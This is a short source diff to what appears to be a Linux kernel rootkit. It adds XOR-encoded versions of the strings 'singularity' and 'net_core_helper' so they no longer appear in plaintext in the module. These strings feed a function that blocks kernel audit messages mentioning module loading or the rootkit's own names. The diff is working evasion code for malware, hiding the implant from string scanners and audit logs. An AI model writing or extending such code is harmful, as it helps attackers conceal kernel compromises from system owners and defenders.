@@ -343,6 +343,22 @@ static notrace bool is_valid_netlink_msg(struct sk_buff *skb)
     return true;
 }
 
+/* F2: XOR-decoded identity strings (key=0x5A); decoded once on first use */
+static notrace const char *nch_str_singularity(void)
+{
+    static unsigned char buf[] = { 0x29,0x33,0x34,0x3d,0x2f,0x36,0x3b,0x28,0x33,0x2e,0x23,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_str_net_core_helper(void)
+{
+    static unsigned char buf[] = { 0x34,0x3f,0x2e,0x05,0x39,0x35,0x28,0x3f,0x05,0x32,0x3f,0x36,0x2a,0x3f,0x28,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+
 static notrace bool should_block_audit_msg(const char *payload, size_t payload_len)
 {
     pid_t msg_pid;
@@ -372,9 +388,9 @@ static notrace bool should_block_audit_msg(const char *payload, size_t payload_l
         /* v6.15: init_module (legacy/insmod path) was not covered */
         if (strnstr(payload, "init_module", payload_len) != NULL)
             return true;
-        if (strnstr(payload, "singularity", payload_len) != NULL)
+        if (strnstr(payload, nch_str_singularity(), payload_len) != NULL)
             return true;
-        if (strnstr(payload, "net_core_helper", payload_len) != NULL)
+        if (strnstr(payload, nch_str_net_core_helper(), payload_len) != NULL)
             return true;
     }
 
